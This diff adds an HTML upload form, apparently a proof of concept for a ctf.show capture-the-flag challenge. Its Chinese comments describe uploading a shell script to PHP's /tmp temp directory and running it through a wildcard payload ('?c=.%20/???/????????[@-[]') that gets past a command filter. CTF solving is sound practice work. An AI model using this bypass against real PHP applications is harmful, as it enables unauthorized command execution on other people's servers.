@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>POST数据包POC</title>
+</head>
+<body>
+<form action="http://15fcdbc8-2b4a-4391-bd72-ebae5569dbe6.challenge.ctf.show/" method="post" enctype="multipart/form-data">
+<!--链接是当前打开的题目链接-->
+<!--提交任意文件，然后在burpsuit上改-->
+<!--
+上传文件的内容是
+#!/bin/sh
+ls
+然后文件就在临时文件目录/tmp/下,而且名字为php 加上六个随机的字符,6个字符可能有大写的情况
+?c=.%20/???/????????[@-[] 这个payload就可以匹配到上传的文件并执行ls命令
+-->
+    <label for="file">文件名：</label>
+    <input type="file" name="file" id="file"><br>
+    <input type="submit" name="submit" value="提交">
+</form>
+</body>
+</html>
